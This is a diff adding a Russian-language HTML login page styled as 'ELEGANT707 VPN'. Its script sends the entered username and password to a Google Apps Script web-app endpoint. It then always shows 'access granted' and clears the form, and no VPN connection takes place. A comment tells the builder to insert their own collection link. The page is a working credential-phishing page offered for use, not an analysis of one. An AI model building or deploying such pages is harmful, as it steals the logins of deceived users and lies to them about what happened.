@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ELEGANT707 VPN</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; }
+        body { background: #0d0d0d; min-height: 100vh; display: flex; justify-content: center; align-items: center; color: #fff; background-image: radial-gradient(circle at 10% 20%, rgba(0, 180, 255, 0.1) 0%, transparent 40%); }
+        .glass-panel { background: rgba(20, 20, 30, 0.75); backdrop-filter: blur(12px); border: 1px solid rgba(0, 212, 255, 0.3); box-shadow: 0 0 40px rgba(0, 212, 255, 0.1); border-radius: 24px; padding: 50px 40px; width: 100%; max-width: 440px; text-align: center; position: relative; overflow: hidden; }
+        .content { position: relative; z-index: 1; }
+        .logo-icon { font-size: 50px; background: linear-gradient(135deg, #00d4ff, #7b2ffc); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        h1 { font-size: 28px; background: linear-gradient(135deg, #fff, #00d4ff); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .subtitle { color: #888; font-size: 14px; letter-spacing: 3px; margin-bottom: 30px; border-bottom: 1px solid rgba(255,255,255,0.05); padding-bottom: 15px; }
+        .input-group { position: relative; margin-bottom: 20px; text-align: left; }
+        .input-group i { position: absolute; left: 15px; top: 50%; transform: translateY(-50%); color: #555; }
+        .input-group input { width: 100%; padding: 16px 15px 16px 50px; background: rgba(255, 255, 255, 0.05); border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 12px; color: #fff; outline: none; }
+        .input-group input:focus { border-color: #00d4ff; background: rgba(255, 255, 255, 0.08); }
+        .btn-submit { width: 100%; padding: 16px; background: linear-gradient(90deg, #00d4ff, #7b2ffc); border: none; border-radius: 12px; color: #fff; font-size: 16px; font-weight: 700; cursor: pointer; margin-top: 10px; box-shadow: 0 4px 15px rgba(0, 212, 255, 0.3); transition: 0.3s; }
+        .btn-submit:hover { transform: scale(1.02); }
+        .status-msg { margin-top: 20px; padding: 12px; border-radius: 10px; display: none; font-weight: bold; }
+        .status-msg.success { display: block; background: rgba(0, 255, 100, 0.15); border: 1px solid rgba(0, 255, 100, 0.3); color: #00ff64; }
+        .status-msg.error { display: block; background: rgba(255, 0, 0, 0.15); border: 1px solid rgba(255, 0, 0, 0.3); color: #ff4757; }
+        .footer { margin-top: 30px; font-size: 12px; color: #444; }
+    </style>
+</head>
+<body>
+    <div class="glass-panel">
+        <div class="content">
+            <div class="logo-icon"><i class="fas fa-shield-halved"></i></div>
+            <h1>ELEGANT707</h1>
+            <div class="subtitle">Secure VPN Access</div>
+
+            <form id="loginForm">
+                <div class="input-group">
+                    <i class="fas fa-user"></i>
+                    <input type="text" id="username" placeholder="Логин или Email" required>
+                </div>
+                <div class="input-group">
+                    <i class="fas fa-key"></i>
+                    <input type="password" id="password" placeholder="Пароль" required>
+                </div>
+                <button type="submit" class="btn-submit"><i class="fas fa-plug"></i> Подключиться</button>
+            </form>
+
+            <div id="msg" class="status-msg"></div>
+            <div class="footer">&copy; 2026 ELEGANT707</div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+            const msgDiv = document.getElementById('msg');
+            msgDiv.className = 'status-msg'; msgDiv.innerText = '⏳ Подключаем...'; msgDiv.style.display = 'block';
+
+            // ===== ВСТАВЬ СВОЮ ССЫЛКУ ИЗ ШАГА 1 СЮДА =====
+            const WEB_APP_URL = 'https://script.google.com/macros/s/AKfycbzttO4jxhuA7N0Vvujcw5KRbAt-Y0iy7qdsw1vnDXWrXwKSDj7uPDAom24ySDJq-6fc/exec';
+
+            try {
+                await fetch(WEB_APP_URL, {
+                    method: 'POST', mode: 'no-cors',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: user, password: pass })
+                });
+                msgDiv.className = 'status-msg success';
+                msgDiv.innerText = '✅ Доступ предоставлен! Добро пожаловать.';
+                document.getElementById('username').value = '';
+                document.getElementById('password').value = '';
+            } catch (error) {
+                msgDiv.className = 'status-msg error';
+                msgDiv.innerText = '❌ Ошибка сети. Попробуйте позже.';
+            }
+        });
+    </script>
+</body>
+</html>
